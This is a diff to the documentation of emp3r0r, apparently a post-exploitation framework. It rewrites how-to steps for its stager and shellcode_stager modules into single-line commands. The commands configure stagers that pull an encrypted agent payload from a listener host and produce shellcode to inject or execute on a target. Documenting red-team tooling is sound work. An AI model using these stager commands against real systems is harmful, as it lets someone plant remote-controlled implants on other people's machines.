@@ -41,13 +41,7 @@ The stager is configured via the `stager` module in the emp3r0r console.
 1.  **Start the Listener**: Serve the encrypted agent payload with the emp3r0r listener (you can reverse proxy it, but the stager cannot pull from arbitrary servers).
 2.  **Configure Stager**:
     ```bash
-    use stager
-    set DOWNLOAD_HOST 192.168.1.100
-    set DOWNLOAD_PORT 8080
-    set DOWNLOAD_PATH /agent.enc
-    set DOWNLOAD_KEY my_secret_key
-    set BUILD_EXE no
-    run
+    stager --DOWNLOAD_HOST 192.168.1.100 --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH /agent.enc --DOWNLOAD_KEY my_secret_key --BUILD_EXE no
     ```
     Build an agent payload for the same transport profile:
     ```bash
@@ -106,13 +100,7 @@ Use the `shellcode_stager` module in the emp3r0r console.
 1.  **Start the Listener**: Ensure your listener is running and serving the payload.
 2.  **Configure Stager**:
     ```bash
-    use shellcode_stager
-    set LISTENER_TYPE HTTP
-    set DOWNLOAD_HOST 192.168.1.100
-    set DOWNLOAD_PORT 8080
-    set DOWNLOAD_PATH /agent.enc
-    set DOWNLOAD_KEY my_secret_key
-    run
+    shellcode_stager --LISTENER_TYPE HTTP --DOWNLOAD_HOST 192.168.1.100 --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH /agent.enc --DOWNLOAD_KEY my_secret_key
     ```
 3.  **Deploy**: The module will generate a shellcode payload that you can inject or execute on the target.
 
